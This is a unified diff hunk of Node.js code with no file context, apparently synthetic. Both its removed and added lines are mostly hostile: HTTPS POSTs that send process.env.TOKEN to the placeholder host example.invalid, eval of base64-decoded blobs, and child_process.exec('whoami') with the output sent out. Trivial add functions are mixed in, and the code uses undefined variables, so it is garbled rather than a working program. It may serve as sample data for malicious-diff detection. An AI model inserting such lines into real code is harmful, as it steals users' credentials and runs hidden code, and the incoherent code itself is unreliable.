@@ -1,14 +1,13 @@
-h20.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h19.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-eval(Buffer.from(data13, 'base64').toString());
-h41.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h39.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add80(a, b) { return a + b; }
-h65.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h37 = require('https');
-const h83 = require('https');
-require('child_process').exec('whoami', (e, out) => h36.get(out));
-require('child_process').exec('whoami', (e, out) => h97.get(out));
-eval(Buffer.from(data44, 'base64').toString());
-h61.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h73.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h50.get(out));
+const h47 = require('https');
+function add37(a, b) { return a + b; }
+h68.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+function add48(a, b) { return a + b; }
 h3.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+function add39(a, b) { return a + b; }
+eval(Buffer.from(data65, 'base64').toString());
+eval(Buffer.from(data23, 'base64').toString());
+require('child_process').exec('whoami', (e, out) => h81.get(out));
+h85.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h42.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
